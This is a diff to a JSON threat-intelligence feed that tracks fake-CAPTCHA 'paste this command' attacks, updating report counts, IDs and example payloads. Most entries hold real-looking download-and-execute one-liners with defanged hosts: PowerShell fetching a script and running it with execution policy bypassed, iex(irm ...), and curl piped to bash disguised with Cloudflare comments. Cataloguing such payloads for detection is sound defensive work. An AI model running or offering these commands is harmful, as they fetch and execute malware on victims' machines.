@@ -689,19 +689,21 @@
   },
   {
     "Pattern": "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl '<URL>';powershell -ep bypass -File $fl\"",
-    "DistinctPayloadCount": 5,
-    "ReportCount": 5,
+    "DistinctPayloadCount": 6,
+    "ReportCount": 6,
     "FirstSeen": "2026-12-07T23:44:25.438000+00:00",
-    "LastSeen": "2026-12-13T23:02:00.700000+00:00",
+    "LastSeen": "2026-12-14T07:12:30.881000+00:00",
     "ReportIds": [
       "cmxdx38dh02j30omld8hal65w",
       "cmxdxo3om02ng0omlywjr7h1z",
       "cmxe13uah03tz0omlyxjwjt6t",
       "cmxgdazz702690omlcxiyqmaq",
-      "cmxmg7sun040s0omlry7stkty"
+      "cmxmg7sun040s0omlry7stkty",
+      "cmxmxqlgw06990oml3r0u0bpt"
     ],
     "PayloadExamples": [
       "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/HOb3znr';powershell -ep bypass -File $fl\"",
+      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/Ni2oCIN';powershell -ep bypass -File $fl\"",
       "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/PiX4YUQ';powershell -ep bypass -File $fl\"",
       "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/WNSBiH4';powershell -ep bypass -File $fl\"",
       "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/sQOeK89';powershell -ep bypass -File $fl\"",
@@ -826,6 +828,21 @@
       "cmd /c \"curl -sL https://ballardinteractive[.]com/OT >nul\";iex(irm nersdeoyioyrpr[.]com/h);exit",
       "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
       "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit"
+    ]
+  },
+  {
+    "Pattern": "curl -fsSL \"<URL>\" | bash # CLOUDFLARE® ALL RIGHTS RESERVED",
+    "DistinctPayloadCount": 2,
+    "ReportCount": 2,
+    "FirstSeen": "2026-12-13T22:59:54.008000+00:00",
+    "LastSeen": "2026-12-14T07:08:40.864000+00:00",
+    "ReportIds": [
+      "cmxmg535k03n60oml12c13bl8",
+      "cmxmxlo1f05u60oml525yupji"
+    ],
+    "PayloadExamples": [
+      "curl -fsSL \"https://api-com[.]cfd/c?ray-id=4tq9wro\" | bash # CLOUDFLARE® ALL RIGHTS RESERVED",
+      "curl -fsSL \"https://api-com[.]cfd/c?ray-id=sqgbqtxqteok85\" | bash # CLOUDFLARE® ALL RIGHTS RESERVED"
     ]
   },
   {
@@ -1319,19 +1336,6 @@
     ],
     "PayloadExamples": [
       "cmd /c start /min powershell -NoProfile -WindowStyle Hidden \"iwr 'https://serviceverifcaptcho[.]com/tos2.js' | iex\" # I am not a robot: Cloudflare Verification ID: 5FZ-41P"
-    ]
-  },
-  {
-    "Pattern": "curl -fsSL \"<URL>\" | bash # CLOUDFLARE® ALL RIGHTS RESERVED",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-13T22:59:54.008000+00:00",
-    "LastSeen": "2026-12-13T22:59:54.008000+00:00",
-    "ReportIds": [
-      "cmxmg535k03n60oml12c13bl8"
-    ],
-    "PayloadExamples": [
-      "curl -fsSL \"https://api-com[.]cfd/c?ray-id=sqgbqtxqteok85\" | bash # CLOUDFLARE® ALL RIGHTS RESERVED"
     ]
   },
   {
